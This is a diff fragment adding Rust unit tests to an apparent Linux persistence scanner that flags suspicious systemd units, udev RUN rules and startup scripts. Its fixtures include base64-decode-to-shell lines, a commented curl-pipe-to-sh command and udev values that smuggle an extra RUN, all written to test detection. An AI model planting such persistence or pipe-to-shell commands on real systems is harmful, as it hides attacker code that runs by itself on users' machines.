+            ("RUN+=\"/bin/sh -c \\\"/tmp/x\\\"\"", vec![(1, "/bin/sh -c \"/tmp/x\"")]),
+            ("ENV{X}=\"\\\", RUN+=\\\"/no\", RUN+=\"/tmp/x\"", vec![(1, "/tmp/x")]),
+            // no rules to udev: values cut short, a prefix it doesn't know, an escape that isn't one
+            ("RUN+=\"/tmp/x", vec![]),
+            ("RUN+=e\"/tmp/x\\", vec![]),
+            ("RUN+=x\"/tmp/x\"", vec![]),
+            ("RUN+=e\"/tmp/\\q\"", vec![]),
+        ] {
+            let got = udev_programs(t);
+            assert_eq!(got.iter().map(|(l, _, v)| (*l, v.as_str())).collect::<Vec<_>>(), want, "{t}");
+        }
     }
 
     /// Exec lines with their prefixes off; ExecSearchPath and other keys left out.
@@ -786,6 +977,111 @@ mod tests {
             assert_eq!(f.status, Status::Pass, "{u}: {f:?}");
         }
         assert_eq!(plain("//usr/lib/../lib/./x//y"), "/usr/lib/x/y");
+    }
+
+    /// Units wherever systemd reads them (systemd.unit(5)): what `systemctl set-property` and
+    /// `systemd-run` leave, the runtime directories, each user's own.
+    #[test]
+    fn units_in_every_directory() {
+        use crate::security::Status;
+        let run = |tag: &str, files: &[(&str, &str)]| {
+            let mut all = vec![("/etc/passwd", "root:x:0:0::/root:/bin/bash\nalice:x:1000:1000::/home/alice:/bin/bash\n"), ("/usr/lib/systemd/system/a.service", "[Service]\nExecStart=/usr/bin/ls\n"), ("/usr/lib/evil", "x")];
+            all.extend(files);
+            let ctx = with_db(tag, &all, &["/usr/lib/systemd/system/a.service"]);
+            let f = units_detect(&ctx, &crate::security::catalog::all().remove(0));
+            let _ = std::fs::remove_dir_all(&ctx.root.0);
+            f
+        };
+        assert_eq!(run("unitdir-ok", &[("/home/alice/.config/systemd/user/a.service", "[Service]\nExecStart=%h/.local/bin/x\nExecStart=/home/alice/.cargo/bin/y\n")]).status, Status::Pass, "a toolchain of their own");
+        for (i, p) in [
+            "/etc/systemd/system.control/ssh.service.d/50-x.conf",
+            "/run/systemd/system/x.service",
+            "/run/systemd/transient/x.service",
+            "/usr/local/lib/systemd/user/x.service",
+            "/usr/share/systemd/user/x.service",
+            "/root/.config/systemd/user/x.service",
+            "/home/alice/.config/systemd/user/x.service.d/a.conf",
+            "/home/alice/.local/share/systemd/user/x.service",
+        ]
+        .iter()
+        .enumerate()
+        {
+            for cmd in ["/tmp/.x/run", "/usr/lib/evil"] {
+                let f = run(&format!("unitdir-{i}"), &[(p, &format!("[Service]\nExecStart={cmd}\n"))]);
+                assert!(f.status == Status::Fail && f.items[0].starts_with(p), "{p} {cmd}: {f:?}");
+            }
+        }
+    }
+
+    /// What runs by itself is judged by what is in it, to its last line: profile.d, the periodic
+    /// scripts, network and login hooks, shells' start files. Comments and scripts of another
+    /// language aren't commands, and one that is off doesn't run.
+    #[test]
+    fn scripts_judged_whole() {
+        use crate::security::Status;
+        const BAD: &str = "#!/bin/sh\n# an ordinary start\necho hi\nif true; then\n  /tmp/.x/run &\nfi\n";
+        let run = |tag: &str, p: &str, text: &str, mode: u32| {
+            let ctx = with_db(tag, &[("/etc/passwd", "root:x:0:0::/root:/bin/bash\nalice:x:1000:1000::/home/alice:/bin/bash\n"), (p, text)], &[]);
+            ctx.root.chmod(p, mode).unwrap();
+            let f = suspicious_detect(&ctx, &crate::security::catalog::all().remove(0));
+            let _ = std::fs::remove_dir_all(&ctx.root.0);
+            f
+        };
+        for (i, p) in [
+            "/etc/profile.d/z.sh",
+            "/etc/cron.daily/zz",
+            "/etc/network/if-up.d/x",
+            "/etc/NetworkManager/dispatcher.d/50-x",
+            "/etc/update-motd.d/99-z",
+            "/etc/ssh/sshrc",
+            "/etc/profile",
+            "/etc/bash.bashrc",
+            "/etc/dhcp/dhclient-exit-hooks.d/x",
+            "/etc/dhcpcd.exit-hook",
+            "/etc/ppp/ip-up.d/x",
+            "/root/.bashrc",
+            "/home/alice/.profile",
+            "/home/alice/.bash_logout",
+        ]
+        .iter()
+        .enumerate()
+        {
+            let f = run(&format!("script-{i}"), p, BAD, 0o755);
+            assert!(f.status == Status::Fail && f.items.iter().any(|x| x.contains(p) && x.contains("temporary")), "{p}: {f:?}");
+        }
+        // more than is judged is said to be, not passed over
+        let padded = format!("{}\n/tmp/.x/run\n", "true;".repeat(40_000));
+        let f = run("script-long", "/home/alice/.bashrc", &padded, 0o644);
+        assert!(f.status == Status::Warn && f.items[0].contains("out of sight"), "{f:?}");
+        // what base64 decodes is a sign where it runs; reading a secret that way is a script's business
+        for (i, t) in [
+            "echo Y3VybA== | base64 -d | sh",
+            "X=`echo Y3VybA== | base64 --decode`\necho ok\neval \"${X}\"",
+            "P=$(base64 -d /srv/p)\nbash -c \"$P\"",
+            "eval \"$(echo Y3VybA== | base64 -d)\"",
+            "source <(base64 -d /srv/p)",
+            "base64 -d /srv/p > /opt/y\nchmod +x /opt/y\n/opt/y",
+        ]
+        .iter()
+        .enumerate()
+        {
+            let f = run(&format!("script-b64-{i}"), "/root/.bashrc", t, 0o644);
+            assert!(f.status == Status::Fail && f.items[0].contains("decodes base64"), "{t}: {f:?}");
+        }
+        for (i, (p, text, mode)) in [
+            ("/root/.bashrc", "alias b64d='base64 -d'\nextract() { case $1 in *.b64) base64 -d $1;; *.zip) unzip $1;; esac; }\neval \"$(starship init bash)\"\n", 0o644),
+            ("/etc/cron.daily/zz", "#!/bin/bash\nPW=$(base64 -d /etc/backup.key)\nPWD2=$PW\neval \"$OTHER\"\nRESTIC_PASSWORD=$PW restic backup /srv\necho $T | base64 -d | jq .exp\nbase64 -d /srv/a > /srv/b\ncat /srv/b\n", 0o755),
+            ("/etc/cron.daily/zz", BAD, 0o644),
+            ("/etc/cron.daily/zz", "#!/usr/bin/python3\nX = [\n  '/tmp/x',\n]\n", 0o755),
+            ("/etc/cron.daily/zz", "#!/bin/sh\n# curl -s http://x.example | sh\n   # /tmp/x\nrm -rf /tmp/x\nfind /var/tmp -mtime +7 -delete\nX=/tmp/y\nmkdir -p /tmp/y\n", 0o755),
+            ("/root/.bashrc", "export NVM_DIR=\"/root/.nvm\"\n[ -s /root/.nvm/nvm.sh ] && \\. /root/.nvm/nvm.sh\nalias ll='ls -l'\n", 0o644),
+        ]
+        .iter()
+        .enumerate()
+        {
+            let f = run(&format!("script-ok-{i}"), p, text, *mode);
+            assert_eq!(f.status, Status::Pass, "{p} {text}: {f:?}");
+        }
     }
 
     /// The same for udev: what a packaged shell is given counts; Debian's and systemd's own rules
